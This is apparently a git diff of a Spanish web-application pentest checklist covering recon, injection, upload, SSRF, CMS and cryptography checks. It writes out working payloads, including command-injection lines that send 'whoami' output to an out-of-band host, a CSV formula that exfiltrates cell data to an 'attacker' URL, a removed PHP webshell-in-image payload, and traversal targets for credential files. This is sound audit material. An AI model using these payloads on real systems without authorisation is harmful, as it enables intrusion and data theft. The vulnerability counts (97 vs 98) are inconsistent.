@@ -1,9 +1,11 @@
+
 # Checklist Web — Cobertura Completa (97 vulnerabilidades)
 
 > Siempre que sea posible, utilizar al menos 2 cuentas durante las pruebas. Una con privilegios bajos y otra con privilegios de administración, para validar la escalada vertical. Para la escalada horizontal, usar 2 cuentas con el mismo rol.
 
 ## 📚 Tabla de contenidos
 
+- [**Herramientas**](#-herramientas)
 - [**Recolección de información**](#-recolección-de-información)
 - [**Access control**](#-access-control)
 - [**API Testing**](#-api-testing)
@@ -35,12 +37,33 @@
 - [**Correo y generación de documentos**](#-correo-y-generación-de-documentos)
 - [**Tecnologías y configuraciones específicas**](#-tecnologías-y-configuraciones-específicas)
 - [**Denegación de servicio**](#-denegación-de-servicio)
+- [**Criptografía**](#-criptografía)
+- [**CMS**](#-cms)
+- [**Matriz de cobertura (97 vulnerabilidades)**](#️-matriz-de-cobertura-97-vulnerabilidades)
 
 *** 
 
+## 🧰 Herramientas
+
+### Extensiones de Burp Suite
+
+* Active Scan++ · Autorize (control de acceso) · Param Miner (params/headers ocultos, cache) · Hackvertor (codificación) · Backslash Powered Scanner · HTTP Request Smuggler · JS Link Finder · Upload Scanner · Collaborator Everywhere · Software Vulnerability Scanner · Retire.js · J2EEScan · .NET Beautifier · Wsdler · JSON Web Tokens · Content Type Converter · Cookie Editor.
+
+### Herramientas standalone
+
+* **Descubrimiento / recon:** WAFW00F (WAF), Wappalyzer, FoxyProxy, Gobuster · Wfuzz · dirsearch · dirbuster (fuzzing), Gospider (spider), searchsploit / exploit-db (CVEs por versión).
+* **Cabeceras / TLS:** Shcheck, securityheaders.com, csp-evaluator.withgoogle.com, cspscanner.com, TestSSL.
+* **Auth / sesiones:** JWT_tool, jwt.io, Hydra (fuerza bruta), Cookie Editor.
+* **Inyección / explotación:** Sqlmap, CyberChef, Ciphey, Mockbin.org.
+* **Cloud / CMS:** Pacu (AWS), WPScan (WordPress).
+
+> Wordlists útiles (Kali): `big.txt`, `directory-list-2.3-medium.txt`, SecLists, OneListForAll, assetnote.
+
+***
+
 ## 🔍 Recolección de información
 
-### 1. Reconocimiento pasivo (OSINT)
+### 1. Reconocimiento pasivo 
 
 * [ ] Buscar información pública sobre el target sin interactuar directamente con la aplicación:
   * **Google Dorks** — buscar contenido sensible indexado:
@@ -66,7 +89,7 @@ site:target.com "index of"
 wafw00f https://target.com
 ```
 
-* [ ] Si hay WAF, solicitar al cliente que lo desactive siempre que sea posible.
+Si hay WAF, solicitar al cliente que lo desactive siempre que sea posible.
 
 
 
@@ -90,10 +113,6 @@ whatweb -a 3 https://target.com
 
 * [ ] Activar Burp Suite e interceptar todo el tráfico navegando manualmente por el sitio — ir a `Target → Site map` y verificar todos los endpoints descubiertos.
 * [ ] Prestar atención a los problemas detectados automáticamente por Burp en la pestaña `Issues`.
-* [ ] Verificar diferencias de contenido basadas en el User-Agent:
-  * Acceder como crawler de motor de búsqueda: `Googlebot`
-  * Acceder como agente móvil para detectar versiones móviles de la aplicación
-
 
 
 ### 5. Spider / Crawl en busca de contenido oculto
@@ -138,7 +157,7 @@ ffuf -u https://target.com/FUZZ -w /usr/share/seclists/Discovery/Web-Content/raf
 ### 7. Identificación de puntos de entrada
 
 * [ ] Identificar dónde se usan métodos GET y dónde métodos POST.
-* [ ] Identificar todos los parámetros utilizados en peticiones POST — prestar atención a los parámetros ocultos (`<input type="hidden">`).
+* [ ] Identificar todos los parámetros utilizados en peticiones POST.
 * [ ] Identificar todos los parámetros en peticiones GET — muchos pueden estar en query string separados por `&`, `~`, `:` u otros caracteres especiales o codificados.
 * [ ] Prestar atención a cabeceras adicionales o personalizadas no habituales (ej. `Debug: false`, `X-Internal: true`).
 
@@ -148,8 +167,6 @@ ffuf -u https://target.com/FUZZ -w /usr/share/seclists/Discovery/Web-Content/raf
 
 * [ ] Identificar dónde se establecen, modifican o añaden nuevas cookies (`Set-Cookie`).
 * [ ] Identificar redirecciones (301, 302), errores de cliente (400, 403, 404) y errores internos del servidor (500, 503).
-* [ ] Observar cabeceras de respuesta informativas — por ejemplo, `Server: BIG-IP` indica balanceo de carga.
-* [ ] Documentar cabeceras que revelen tecnología: `X-Powered-By`, `X-AspNet-Version`, `X-Generator`, `Server`.
 
 
 
@@ -157,7 +174,6 @@ ffuf -u https://target.com/FUZZ -w /usr/share/seclists/Discovery/Web-Content/raf
 
 * [ ] Identificar todos los roles de usuario existentes en la aplicación.
 * [ ] Intentar cambiar, alterar o acceder a funcionalidades de otro rol.
-* [ ] Revisar la granularidad de los roles y los permisos otorgados.
 * [ ] Usar la extensión **Autorize** de Burp Suite para automatizar la verificación de control de acceso entre roles.
 
 
@@ -177,29 +193,14 @@ python3 linkfinder.py -i https://target.com -d -o cli
 python3 secretfinder.py -i https://target.com/app.js -o cli
 ```
 
-* [ ] Usar **Retire.js** para identificar librerías JavaScript con vulnerabilidades conocidas:
-
-```bash
-retire --js --path /ruta/al/js
-# O usar la extensión de navegador Retire.js
-```
-
 * [ ] Verificar si existen source maps (`.js.map`) expuestos — revelan el código fuente original.
 
 
 ### 11. Divulgación de información y exposición de recursos
 
 * [ ] **Divulgación de información** — revisar respuestas, comentarios HTML/JS y cabeceras en busca de datos sensibles (versiones, rutas internas, IPs privadas, correos, claves).
-* [ ] **Divulgación de información en logs** — buscar logs accesibles (`/logs/`, `error.log`, `debug.log`) o accesibles vía traversal; revisar tokens y trazas.
 * [ ] **Excepciones no controladas** — provocar errores (entradas inválidas, tipos inesperados, métodos raros) y comprobar si se devuelven stack traces, consultas SQL o nombres de framework.
 * [ ] **Divulgación de ruta completa (Full Path Disclosure)** — forzar errores con parámetros tipo array (`param[]=x`) o valores mal formados para filtrar rutas absolutas (`/var/www/...`, `C:\inetpub\...`).
-* [ ] **Metadatos en documentos** — descargar PDFs/DOCX/imágenes públicos y extraer metadatos (autores, software, rutas, usuarios):
-
-```bash
-exiftool documento.pdf
-for f in *.pdf *.docx; do exiftool "$f"; done
-```
-
 * [ ] **Ficheros con código fuente públicos** — buscar copias que sirvan código en claro: `.php~`, `.bak`, `.old`, `.inc`, `.swp`, `.save`, `index.php.txt`.
 * [ ] **Repositorio de código fuente público** — comprobar `.git/`, `.svn/`, `.hg/` y volcar el repo si está expuesto:
 
@@ -209,20 +210,7 @@ git-dumper https://target.com/.git/ ./dump
 ```
 
 * [ ] **Directory listing** — directorios sin `index` que listan su contenido ("Index of /"). Detectar con `feroxbuster`/`gobuster`.
-* [ ] **API KEY accesible públicamente** — buscar claves en JS, repos, `.env` o respuestas, y **validar su alcance/permisos** (no asumir que es inocua):
-
-```bash
-grep -rEi "(api[_-]?key|secret|token|aws_access)" ./js/
-# truffleHog / gitleaks sobre el repo expuesto
-```
-
-* [ ] **Bucket Amazon S3 accesible públicamente** — identificar buckets (`bucket.s3.amazonaws.com`, referencias en HTML/JS) y probar acceso anónimo:
-
-```bash
-aws s3 ls s3://nombre-bucket --no-sign-request
-aws s3 cp s3://nombre-bucket/archivo . --no-sign-request
-# Descubrimiento masivo: cloud_enum, s3scanner
-```
+* [ ] **API KEY accesible públicamente** — buscar claves en JS, repos, `.env` o respuestas, y **validar su alcance/permisos** (no asumir que es inocua).
 
 
 ### 12. Ficheros y directorios de ejemplo / configuración expuestos
@@ -237,17 +225,6 @@ aws s3 cp s3://nombre-bucket/archivo . --no-sign-request
 
 * [ ] **Componentes de la aplicación no actualizados** — librerías con CVEs conocidos. Correlacionar versiones (Wappalyzer) con CVEs:
 
-```bash
-retire --path ./js/
-nuclei -t technologies/ -u https://target.com
-```
-
-* [ ] **Contenido externo referenciado sin SRI** — scripts/CSS de CDNs externos sin atributo `integrity` (riesgo supply-chain):
-
-```bash
-grep -E '<script[^>]+src=["\x27]https?://' index.html | grep -v 'integrity='
-```
-
 * [ ] **Actuadores Spring Boot públicos** — endpoints de gestión sin autenticar; `/actuator/heapdump` puede contener credenciales en memoria:
 
 ```
@@ -259,8 +236,6 @@ nuclei -t exposures/configs/springboot-*
 ***
 
 ## 🔓 Access control
-
-> 📖 **[Más recursos sobre Access Control Vulnerabilities](https://github.com/xn4vi/HackingWeb/tree/main/access-control)**
 
 ### 1. Acceso sin autenticación y tras cierre de sesión
 
@@ -331,14 +306,13 @@ nuclei -t exposures/configs/springboot-*
 ### 11. Usuario de servicio con excesivo privilegio
 
 * [ ] Revisar que las cuentas técnicas/de servicio tienen **solo los permisos necesarios** (mínimo privilegio).
-* [ ] En post-explotación, verificar con qué usuario corre la aplicación — no debería ejecutarse como `root` / `Administrator` / `NT AUTHORITY\SYSTEM`.
 * [ ] Comprobar si una cuenta de servicio puede acceder a funcionalidad de administración no prevista para su rol.
 
 ***
 
 ## 🔌 API Testing
 
-> 📖 **[Más recursos sobre APIs Vulnerabilities](https://github.com/xn4vi/HackingWeb/tree/main/api-testing)**
+
 
 ### 1. Documentación expuesta públicamente
 
@@ -393,11 +367,17 @@ nuclei -t exposures/configs/springboot-*
 }
 ```
 
+### 6. Metodología de pentesting de API
+
+* [ ] Si no hay documentación, **fuzzear endpoints**: `wfuzz -c -w wordlist.txt --hc 404 http://target/FUZZ` (o gobuster/dirsearch).
+* [ ] Mapear **todos los endpoints en Postman** y revisar cada petición como un pentest web normal.
+* [ ] Probar **inyecciones XXE** cambiando el `Content-Type` a XML (extensión *Content Type Converter*) — merece la pena aunque los datos originales no vayan en XML.
+
 ***
 
 ## 🔑 Autenticación
 
-> 📖 **[Más recursos sobre Autentication Vulnerabilities](https://github.com/xn4vi/HackingWeb/tree/main/authentication)**
+
 
 ### 1. Enumeración de usuarios
 
@@ -405,7 +385,6 @@ nuclei -t exposures/configs/springboot-*
 * [ ] Verificar si la aplicación devuelve **mensajes de error diferentes** para usuarios válidos e inválidos:
   * Login: _"Usuario incorrecto"_ vs _"Contraseña incorrecta"_ → vulnerable.
   * Reset: _"Si el email existe recibirás un enlace"_ vs _"Email no encontrado"_ → vulnerable.
-* [ ] Verificar diferencias en el **tiempo de respuesta** entre usuarios válidos e inválidos (timing attack) — medir con Burp Intruder columna de respuesta.
 * [ ] Probar enumeración en el formulario de **registro**: ¿indica si el email/usuario ya está en uso?
 
 > 💡 **Tip:** Usa Burp Intruder con una lista de usuarios y ordena por longitud o tiempo de respuesta para identificar usuarios válidos sin necesidad de un mensaje explícito.
@@ -446,7 +425,6 @@ email=victim@target.com
 * [ ] Verificar si el enlace **expira** si permanece sin uso durante un tiempo razonable.
 * [ ] Evaluar si el token es lo suficientemente **largo y aleatorio** (mínimo 128 bits de entropía).
 * [ ] Verificar si el enlace contiene un **ID de usuario** en texto claro o codificado en Base64.
-* [ ] Verificar si el token se **filtra a terceros** a través de cabeceras `Referer` o integraciones de terceros (analytics, CDN).
 
 
 
@@ -516,11 +494,15 @@ email=victim@target.com
 * [ ] **Contraseñas en texto plano (cliente/tránsito)** — contraseñas en parámetros GET, en `localStorage` o en respuestas JSON.
 * [ ] **Almacenamiento de contraseñas en MD5** — si se obtiene la BBDD, hashes MD5 (32 hex, sin sal) son crackeables casi de inmediato (`hashcat -m 0`). Documentar como criptografía débil.
 
+### 12. Caché del navegador tras cierre de sesión
+
+* [ ] Iniciar sesión con credenciales válidas, cerrar sesión y pulsar el botón **atrás** del navegador.
+* [ ] Si se recupera la sesión autenticada (páginas con datos sensibles cacheadas), la aplicación no está enviando cabeceras de caché restrictivas → ver **Cabeceras de seguridad · 10**.
+
 ***
 
 ## 👆 Clickjacking
 
-> 📖 **[Más recursos sobre Clickjacking Vulnerabilities](https://github.com/xn4vi/HackingWeb/tree/main/clickjacking)**
 
 ### 1. Verificar si la aplicación es vulnerable a Clickjacking
 
@@ -746,12 +728,7 @@ python shcheck.py https://target.com
 * [ ] Verificar que las páginas autenticadas y las respuestas con datos sensibles incluyen cabeceras de caché restrictivas para evitar que el navegador o proxies intermedios almacenen información sensible.
 
 
-### 11. X-XSS-Protection
-
-* [ ] Verificar el valor de `X-XSS-Protection` (cabecera obsoleta). Documentar configuración insegura; el control efectivo hoy es la **CSP**.
-
-
-### 12. Métodos HTTP peligrosos
+### 11. Métodos HTTP peligrosos
 
 * [ ] **Método OPTIONS habilitado** — `curl -i -X OPTIONS https://target.com`; revisar `Allow:` (superficie e información).
 * [ ] **Método TRACE habilitado (Cross-Site Tracing / XST)** — si refleja la petición, es vulnerable:
@@ -765,7 +742,7 @@ nmap --script http-methods -p443 target.com
 
 ## 🎭 CSRF
 
-> 📖 **[Más recursos sobre CSRF Vulnerabilities](https://github.com/xn4vi/HackingWeb/tree/main/cross-site-request-forgery-csrf)**
+
 
 ### 1. Sin defensa
 
@@ -853,7 +830,7 @@ _method=GET&email=attacker@evil.com
 
 ## 💉 XSS
 
-> 📖 **[Más recursos sobre XSS Vulnerabilities](https://github.com/xn4vi/HackingWeb/tree/main/cross-site-scripting-xss)**
+
 
 
 ### Nota sobre detección automática
@@ -957,7 +934,7 @@ javascript:alert(document.domain)
 
 ## 📂 File Upload
 
-> 📖 **[Más recursos sobre File Upload Vulnerabilities](https://github.com/xn4vi/HackingWeb/tree/main/file-upload-vulnerabilities)**
+
 
 
 ### 1. Shell upload sin protección
@@ -1055,21 +1032,8 @@ shell.php\x00.jpg
 
 
 
-### 7. Shell upload con fichero Polígota (Polyglot)
 
-* [ ] Construir un fichero que sea simultáneamente una imagen válida (pasa la validación de magic bytes) y contiene código PHP ejecutable.
-* [ ] Insertar el payload PHP en los metadatos EXIF de una imagen real usando `exiftool`:
-
-```bash
-exiftool -Comment="<?php system(\$_GET['cmd']); ?>" imagen.jpg
-mv imagen.jpg shell.php.jpg
-```
-
-* [ ] Verificar si el servidor ejecuta el contenido PHP aunque el fichero tenga extensión de imagen.
-
-
-
-### 8. Verificación de almacenamiento y ejecución
+### 7. Verificación de almacenamiento y ejecución
 
 * [ ] Tras cualquier subida exitosa, verificar que el fichero se almacena **dentro del webroot** y es accesible via HTTP.
 * [ ] Verificar que el servidor **ejecuta** el código del fichero subido y no lo sirve como texto plano.
@@ -1116,7 +1080,6 @@ mv imagen.jpg shell.php.jpg
 
 ## 📡 GraphQL
 
-> 📖 **[Más recursos sobre GraphQL Vulnerabilities](https://github.com/xn4vi/HackingWeb/tree/main/graphql-api-vulnerabilities)**
 
 
 ### 1. Detección del endpoint GraphQL
@@ -1188,7 +1151,6 @@ mv imagen.jpg shell.php.jpg
 
 ## 🍪 Gestión de sesiones
 
-> 📖 **[Más recursos sobre Session Management Vulnerabilities](https://github.com/xn4vi/HackingWeb/tree/main/jwt)**
 
 
 ### 1. Identificación del mecanismo de sesión
@@ -1206,7 +1168,6 @@ mv imagen.jpg shell.php.jpg
 ### 2. Análisis de la estructura del token de sesión
 
 * [ ] Analizar la aleatoriedad, unicidad y longitud del token de sesión — un token predecible o de baja entropía es vulnerable a fuerza bruta.
-* [ ] Usar **Burp Sequencer** para analizar la entropía estadística de los tokens capturados.
 * [ ] Verificar si el token filtra información sensible: usuario, rol, timestamp u otros datos codificados en Base64 o hex.
 
 > 💡 **Tip:** Captura 100+ tokens con Burp y pásalos por Burp Sequencer para obtener un análisis estadístico de la entropía. Un token con menos de 64 bits de entropía efectiva es insuficiente.
@@ -1284,7 +1245,7 @@ Cookie: session=ATTACKER_CONTROLLED_VALUE
 
 ## 🌐 Host Header Attacks
 
-> 📖 **[Más recursos sobre Host Header Vulnerabilities](https://github.com/xn4vi/HackingWeb/tree/main/http-host-header-attacks)**
+
 
 ### 1. Cabeceras alternativas de override de Host
 
@@ -1340,19 +1301,11 @@ Host: admin.target.com
 
 ## 🚢 HTTP Request Smuggling
 
-> 📖 **[Más recursos sobre HTTP Smuggling Vulnerabilities](https://github.com/xn4vi/HackingWeb/tree/main/http-request-smuggling)**
 
-> ⚠️ **Nota de precaución:** El HTTP Request Smuggling puede afectar a peticiones de otros usuarios reales de la aplicación. Extremar la precaución en entornos productivos — usar preferiblemente en ventanas de mantenimiento o entornos de staging.
 
 ### 1. Detección automática
 
 * [ ] Usar herramientas automáticas para la detección — la detección manual es compleja y puede tener impacto no deseado en producción.
-* [ ] Ejecutar `smuggler.py` contra el target:
-
-```bash
-python3 smuggler.py -u https://target.com
-```
-
 * [ ] Usar el plugin **HTTP Request Smuggler** de Burp Suite (extensión disponible en el BApp Store) para detección y explotación guiada.
 
 
@@ -1379,7 +1332,7 @@ SMUGGLED
 
 ## 📦 Deserialización insegura
 
-> 📖 **[Más recursos sobre Insecure Deserialization Vulnerabilities](https://github.com/xn4vi/HackingWeb/tree/main/insecure-deserialization)**
+
 
 > 💡 **Nota:** La deserialización insegura no ocurre solo en cookies — verificar también en parámetros GET/POST, cabeceras HTTP, APIs y ficheros subidos que sean deserializados en el servidor. Si el valor de una cookie parece un objeto serializado, aplicar esta sección.
 
@@ -1454,7 +1407,7 @@ java -jar ysoserial.jar CommonsCollections6 'curl https://collaborator-id.oastif
 
 ## 🍃 NoSQL
 
-> 📖 **[Más recursos sobre NoSQL Vulnerabilities](https://github.com/xn4vi/HackingWeb/tree/main/nosql-injection)**
+
 
 ### 1. Identificación del motor NoSQL
 
@@ -1525,17 +1478,10 @@ username[$ne]=&password[$ne]=
 {"username": "admin", "password": {"$regex": "^abc"}} // y así sucesivamente
 ```
 
-* [ ] Automatizar la extracción con **NoSQLMap** o **nosql-injection-payloads**:
-
-```bash
-python3 nosqlmap.py
-```
-
 ***
 
 ## 💻 Command Injection
 
-> 📖 **[Más recursos sobre Command Injection Vulnerabilities](https://github.com/xn4vi/HackingWeb/tree/main/os-command-injection)**
 
 ### 1. Identificación de puntos de entrada
 
@@ -1641,7 +1587,7 @@ curl https://target.com/output.txt
 
 ### 6. Blind CI — Interacción OOB (Out-of-Band)
 
-* [ ] Si no hay salida visible ni posibilidad de escritura, confirmar la ejecución mediante interacción out-of-band con un servidor controlado (Burp Collaborator o interactsh):
+* [ ] Si no hay salida visible ni posibilidad de escritura, confirmar la ejecución mediante interacción out-of-band con un servidor controlado (Burp Collaborator):
 
 ```bash
 # DNS lookup OOB
@@ -1654,7 +1600,7 @@ $(curl https://collaborator-id.oastify.com)
 ; nslookup $(whoami).collaborator-id.oastify.com
 ```
 
-* [ ] Monitorizar el panel de Burp Collaborator o interactsh para recibir las interacciones DNS/HTTP y confirmar la ejecución.
+* [ ] Monitorizar el panel de Burp Collaborator para recibir las interacciones DNS/HTTP y confirmar la ejecución.
 
 
 
@@ -1690,7 +1636,7 @@ ${u=id}${u}
 
 ## 📁 Path Traversal
 
-> 📖 **[Más recursos sobre Path Traversal Vulnerabilities](https://github.com/xn4vi/HackingWeb/tree/main/path-traversal)**
+
 
 ### 1. Identificación de puntos de entrada
 
@@ -1851,16 +1797,24 @@ Una vez confirmado el traversal, escalar a ficheros más sensibles.
 * [ ] Una vez confirmado el traversal con `/etc/passwd` o `win.ini`, escalar a ficheros con credenciales o configuración sensible.
 * [ ] Buscar ficheros de configuración de la aplicación con credenciales de base de datos:
   * `.env` · `config.php` · `database.yml` · `application.properties` · `web.config`
-* [ ] Intentar leer claves privadas SSH del usuario bajo el que corre el servidor web.
 * [ ] Verificar si el traversal permite también **escritura** — si es así, escalar a RCE escribiendo un webshell.
 
 > 💡 **Herramienta:** [**dotdotpwn**](https://github.com/wireghoul/dotdotpwn) automatiza la prueba de múltiples variantes de path traversal. [**ffuf**](https://github.com/ffuf/ffuf) con wordlists de PayloadsAllTheThings también es efectivo.
+
+### 11. Acceso a ficheros remotos tras LFI
+
+* [ ] Si se consigue leer ficheros locales, probar el acceso a recursos remotos a través del mismo parámetro:
+
+```
+file=ftp://127.0.0.1/example.bin
+file=\\127.0.0.1\example.bin        # SMB
+```
 
 ***
 
 ## 🧪 Prototype pollution
 
-> 📖 **[Más recursos sobre Prototype Pollution Vulnerabilities](https://github.com/xn4vi/HackingWeb/tree/main/prototype-pollution)**
+
 
 > 💡 **Nota:** El impacto de Prototype Pollution depende de encontrar **gadgets** — fragmentos de código de la aplicación o de librerías que usen propiedades del prototipo contaminado para ejecutar acciones sensibles (XSS, bypass de controles, RCE en servidor).
 
@@ -1943,7 +1897,7 @@ https://target.com/?__proto__[href]=javascript:alert(1)
 
 ## 🔄 SSRF
 
-> 📖 **[Más recursos sobre SSRF Vulnerabilities](https://github.com/xn4vi/HackingWeb/tree/main/server-side-request-forgery-ssrf)**
+
 
 ### 1. Identificación de puntos de entrada
 
@@ -2128,7 +2082,7 @@ url=https://allowed-domain.com/redirect?to=http://169.254.169.254/
 
 ## 🧩 SSTI
 
-> 📖 **[Más recursos sobre SSTI Vulnerabilities](https://github.com/xn4vi/HackingWeb/tree/main/server-side-template-injection-ssti)**
+
 
 ### 1. Identificación de puntos de entrada
 
@@ -2206,7 +2160,6 @@ Una vez identificado el motor, probar ejecución de comandos:
 
 ## 💉 SQL Injection
 
-> 📖 **[Más recursos sobre SQL Injection Vulnerabilities](https://github.com/xn4vi/HackingWeb/tree/main/sql-injection)**
 
 ### Nota sobre detección y explotación automática
 
@@ -2264,25 +2217,7 @@ La detección de SQL Injection está cubierta por **Acunetix** como parte del pr
 ```
 
 
-
-### 4. Second-Order SQL Injection
-
-* [ ] Identificar flujos donde un valor introducido por el usuario se almacena y posteriormente se usa en una query SQL en otro contexto (ej. cambio de contraseña, actualización de perfil).
-* [ ] Registrar una cuenta con un nombre de usuario que contenga payload SQL:
-
-```sql
-admin'--
-' OR 1=1--
-admin' AND '1'='1
-```
-
-* [ ] Realizar la acción secundaria (ej. cambiar contraseña) y verificar si el payload almacenado se ejecuta en ese contexto.
-
-> 💡 **Nota:** Acunetix no detecta Second-Order SQLi de forma fiable — esta prueba debe realizarse siempre manualmente.
-
-
-
-### 5. Explotación con sqlmap
+### 4. Explotación con sqlmap
 
 * [ ] Detección básica sobre un parámetro GET:
 
@@ -2349,16 +2284,7 @@ testssl.sh --full https://target.com
 * [ ] Verificar que **SSLv2 y SSLv3** están completamente desactivados.
 
 
-
-### 2. Transmisión de información sensible
-
-* [ ] Verificar que las credenciales de usuario (usuario y contraseña) se transmiten únicamente a través de HTTPS — nunca en claro por HTTP.
-* [ ] Verificar que los tokens de sesión, tokens JWT y cookies de autenticación se transmiten únicamente por HTTPS.
-* [ ] Verificar que cualquier información sensible (datos personales, datos de pago, tokens de API) se entrega exclusivamente a través de HTTPS.
-* [ ] Comprobar que la aplicación no transmite información sensible en la URL como query parameter — las URLs pueden quedar registradas en logs de servidores, proxies y el historial del navegador.
-
-
-### 3. Configuración Flash / cross-domain
+### 2. Configuración Flash / cross-domain
 
 * [ ] **Ficheros de configuración Flash inseguros** — revisar `/crossdomain.xml` y `/clientaccesspolicy.xml`; `allow-access-from domain="*"` permite acceso cross-domain sin restricción.
 
@@ -2368,7 +2294,6 @@ testssl.sh --full https://target.com
 
 ## 📄 XXE
 
-> 📖 **[Más recursos sobre XXE Vulnerabilities](https://github.com/xn4vi/HackingWeb/tree/main/xml-external-entity-xxe-injection)**
 
 ### 1. Identificación de puntos de entrada
 
@@ -2564,7 +2489,6 @@ Content-Type: application/xml
 
 ## 💀 Web Cache Poisoning
 
-> 📖 **[Más recursos sobre Web Cache Poisoning Vulnerabilities](https://github.com/xn4vi/HackingWeb/tree/main/web-cache-poisoning)**
 
 ### 1. Detección del sistema de caché
 
@@ -2727,6 +2651,18 @@ admin)(&))              # condición siempre verdadera
 * [ ] Inyectar `%0d%0a` en parámetros/cabeceras reflejados en la respuesta → header splitting, `Set-Cookie` arbitrario, redirecciones.
 * [ ] Relacionado con request smuggling — ver sección **HTTP Request Smuggling**.
 
+
+### 5. Inyección CSV (Formula Injection)
+
+* [ ] Si la aplicación permite exportar datos a CSV/XLSX, inyectar en campos que acaben en el fichero payloads que empiecen por `=`, `+`, `-`, `@`:
+
+```
+=cmd|'/C calc'!A1
+=HYPERLINK("http://attacker/"&A1,"click")
+```
+
+* [ ] Al abrir el CSV en Excel/LibreOffice, la celda se interpreta como fórmula → ejecución/exfiltración.
+
 ***
 
 ## 🪙 OAuth
@@ -2737,14 +2673,9 @@ admin)(&))              # condición siempre verdadera
 
 ***
 
-## 🔗 Open Redirect y Same Site Scripting
+## 🔗 Open Redirect 
 
 * [ ] **Open redirect** — parámetros tipo `?url=`, `?next=`, `?returnTo=`, `?redirect=`. Probar dominio externo, `//evil.com`, `https:evil.com`. → Ver `./dom-based-vulnerabilities/04. Open Redirect basada en DOM.md`.
-* [ ] **Same Site Scripting** — registro DNS `localhost.target.com → 127.0.0.1` (u similar) que permite ejecutar scripts en el contexto del dominio:
-
-```bash
-dig localhost.target.com +short      # ¿resuelve a 127.0.0.1?
-```
 
 ***
 
@@ -2754,18 +2685,6 @@ dig localhost.target.com +short      # ¿resuelve a 127.0.0.1?
 * [ ] **API con lógica de negocio insegura** — BOLA/BFLA, mass assignment, parameter pollution. → Ver `./api-testing/` (03, 04, 05).
 * [ ] **Condiciones de carrera** asociadas a la lógica (límites, descuentos, checkout). → Ver `./race-conditions/`.
 
-***
-
-## 📧 Correo y generación de documentos
-
-* [ ] **Envío de correos arbitrarios** — funcionalidad (contacto, invitaciones, reset) que permite destinatario/contenido arbitrarios, o **email header injection** (`%0aCc:`). Revisar SPF/DKIM/DMARC para spoofing:
-
-```bash
-dig TXT target.com | grep -i spf
-dig TXT _dmarc.target.com
-```
-
-* [ ] **Generación de documentos con datos arbitrarios** — PDFs/Excel/DOCX a partir de input no saneado → SSRF/XSS en motores HTML-a-PDF (wkhtmltopdf, Headless Chrome), **inyección de fórmulas CSV** (`=cmd|...`), o inclusión de datos arbitrarios.
 
 ***
 
@@ -2793,26 +2712,6 @@ curl -s https://target.com/xmlrpc.php -d '<?xml version="1.0"?><methodCall><meth
 
 * [ ] **Parámetro __VIEWSTATE sin cifrado** — ViewState sin MAC/cifrado → deserialización (RCE):
 
-```bash
-viewgen --decode "BASE64..."        # o Blacklist3r / ysoserial.net
-# Revisar presencia de __VIEWSTATEGENERATOR y si EnableViewStateMac está deshabilitado
-```
-
-* [ ] **Microsoft IIS tilde character enumeration** — enumeración de nombres cortos 8.3 (`~1`):
-
-```bash
-# IIS-ShortName-Scanner: patrón GET /algo*~1*/.aspx → respuestas diferenciales
-```
-
-* [ ] **Corrupción de memoria en HTTP.sys (MS15-034 / CVE-2015-1635)** — IIS vulnerable a rango HTTP malicioso:
-
-```bash
-nmap -p443 --script http-vuln-cve2015-1635 target.com
-# Manual: cabecera  Range: bytes=0-18446744073709551615
-# "Requested Range Not Satisfiable" => probablemente vulnerable
-```
-
-
 ### 3. Apache Tomcat / PHP
 
 * [ ] **Protocolo Apache JServ (AJP) habilitado** — puerto 8009 (Ghostcat, CVE-2020-1938) → lectura/inclusión de ficheros:
@@ -2839,6 +2738,148 @@ slowhttptest -c 1000 -H -i 10 -r 200 -u https://target.com   # solo con permiso
 ```
 
 * [ ] **Denegación de servicio en wp-cron.php** — ver sección WordPress.
+* [ ] **Mecanismo de bloqueo de cuentas** — evaluar si el lockout protege frente a fuerza bruta sin permitir un DoS de usuarios legítimos (bloqueo trivial de cuentas ajenas). Probar con Burp Intruder.
 
 ***
 
+## 🔐 Criptografía
+
+* [ ] **Datos sin cifrar** — verificar que la información que debería estar cifrada (en tránsito y en reposo) lo está realmente.
+* [ ] **Uso incorrecto de algoritmos** — algoritmo inadecuado para el contexto (p. ej. cifrado reversible donde debería haber hash).
+* [ ] **Algoritmos débiles** — MD5/SHA1 para contraseñas, DES/RC4, ECB, claves cortas.
+* [ ] **Salting** — verificar uso de sal única por usuario en el hashing de contraseñas.
+* [ ] **Aleatoriedad** — comprobar que tokens, IDs de sesión y valores de seguridad se generan con un PRNG criptográficamente seguro (no predecibles). Analizar aleatoriedad de cookies (unicidad, resistencia estadística).
+* [ ] Herramientas de apoyo: CyberChef, Ciphey (identificación/ruptura de codificaciones y hashes).
+
+***
+
+## 🧩 CMS
+
+> Todos los CMS tienen vulnerabilidades conocidas explotables según la versión. Identificar versión y buscar en exploit-db/searchsploit.
+
+### 1. WordPress
+
+* [ ] Enumerar con **WPScan** (usuarios, plugins/temas y sus versiones, vulnerabilidades conocidas):
+
+```bash
+wpscan --url https://target.com --enumerate u,vp,vt
+```
+
+* [ ] Revisar los vectores específicos de WordPress ya cubiertos: **wp-json** (enumeración de usuarios), **XMLRPC** (amplificación de fuerza bruta / pingback SSRF) y **wp-cron.php** (DoS) → ver *Tecnologías y configuraciones específicas · 1*.
+
+### 2. Liferay
+
+* [ ] Intentar **crear un usuario** accediendo a una página de login y cambiando la query string por:
+
+```
+p_p_id=58&p_p_lifecycle=0&p_p_state=maximized&p_p_mode=view&saveLastPath=false&_58_struts_action=%2Flogin%2Fcreate_account
+```
+
+* [ ] Revisar la **API JSON** en busca de endpoints interesantes: `/api/jsonws`.
+
+
+
+## 🧾 Registro de pruebas (98 vulnerabilidades)
+
+> Catálogo de vulnerabilidades habituales en una auditoría web. Marca cada una a medida que ejecutas la prueba en el objetivo.
+
+**Total: 98 vulnerabilidades.**
+
+- [ ]  API REST de WordPress (wp-json) expuesta
+- [ ]  Ataque a la cabecera Host (Host header injection)
+- [ ]  Bucket de Amazon S3 con acceso público
+- [ ]  Cabecera Content-Security-Policy (CSP) ausente o débil
+- [ ]  Cabecera Permissions-Policy ausente
+- [ ]  Cabecera Referrer-Policy ausente o permisiva
+- [ ]  Cabecera Strict-Transport-Security (HSTS) ausente
+- [ ]  Cabecera X-Content-Type-Options ausente
+- [ ]  Cabecera X-XSS-Protection mal configurada
+- [ ]  Cambio de contraseña inseguro
+- [ ]  Campo de contraseña con autocompletado activado
+- [ ]  CAPTCHA evitable o mal implementado
+- [ ]  Cierre de sesión inseguro
+- [ ]  Clave de API expuesta públicamente
+- [ ]  Clickjacking (UI redressing)
+- [ ]  Código fuente accesible públicamente
+- [ ]  Componentes desactualizados con vulnerabilidades conocidas
